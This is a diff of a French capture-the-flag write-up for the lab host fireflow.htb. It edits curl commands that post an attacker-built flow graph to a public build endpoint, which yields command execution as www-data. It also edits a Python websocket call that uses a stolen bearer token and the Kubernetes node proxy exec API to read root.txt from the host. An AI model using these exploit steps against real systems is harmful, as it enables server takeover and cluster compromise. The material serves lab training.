@@ -70,7 +70,7 @@ curl -sk https://flow.fireflow.htb/api/v1/flows/7d84d636-...
 Le flux public, lui, est lisible par tous via l'endpoint dédié et renvoie le graphe complet (~57 Ko) :
 
 ```bash
-curl -sk https://flow.fireflow.htb/api/v1/flows/public_flow/7d84d636-af65-42e4-ac38-26e867052c25
+curl -sk -c cookies.txt https://flow.fireflow.htb/api/v1/flows/public_flow/7d84d636-af65-42e4-ac38-26e867052c25
 # {"name":"Agent Dev","description":"Flow to test agent capabilities","data":{"nodes":[...]}}
 ```
 
@@ -105,16 +105,16 @@ class TextOperations(Component):
         return Message(text=out.stdout + out.stderr)
 ```
 
-On câble ce composant dans le graphe `ChatInput → … → ChatOutput`, on POST le graphe sur l'endpoint de build public, puis on lit le flux d'événements pour récupérer la sortie :
+On câble ce composant dans le graphe `ChatInput → … → ChatOutput`, on POST le graphe sur l'endpoint de build public, puis on lit le flux d'événements pour récupérer la sortie. Le cookie `client_id` enregistré plus haut est requis : `/api/v1/build_public_tmp/{flow_id}/flow` le transmet à `verify_public_flow_and_get_user`, donc les deux appels envoient ce fichier de cookies.
 
 ```bash
 # 1) soumettre le graphe de l'attaquant (corps = le JSON du flux public, code du composant remplacé)
-curl -sk -X POST https://flow.fireflow.htb/api/v1/build_public_tmp/<FLOW_ID>/flow \
+curl -sk -b cookies.txt -X POST https://flow.fireflow.htb/api/v1/build_public_tmp/<FLOW_ID>/flow \
      -H 'Content-Type: application/json' --data @evil-build-body.json
 # {"job_id":"<JOB_ID>"}
 
 # 2) lire le flux d'événements de l'exécution pour collecter stdout
-curl -sk "https://flow.fireflow.htb/api/v1/build_public_tmp/<JOB_ID>/events"
+curl -sk -b cookies.txt "https://flow.fireflow.htb/api/v1/build_public_tmp/<JOB_ID>/events"
 # ... la sortie du composant est livrée comme message de chat :
 # uid=33(www-data) gid=33(www-data) groups=33(www-data)
 # fireflow
@@ -243,7 +243,7 @@ url = ("wss://" + os.environ["KUBERNETES_SERVICE_HOST"] +
        "/api/v1/nodes/fireflow/proxy/exec/monitoring/"
        "prometheus-prometheus-node-exporter-<id>/node-exporter"
        "?command=cat&command=%2Fhost%2Froot%2Froot%2Froot.txt"
-       "&stdin=false&stdout=true&stderr=true&tty=false")
+       "&output=1&error=1")
 ws = websocket.create_connection(url, subprotocols=["v4.channel.k8s.io"],
         header=["Authorization: Bearer " + token],
         sslopt={"cert_reqs": ssl.CERT_NONE})
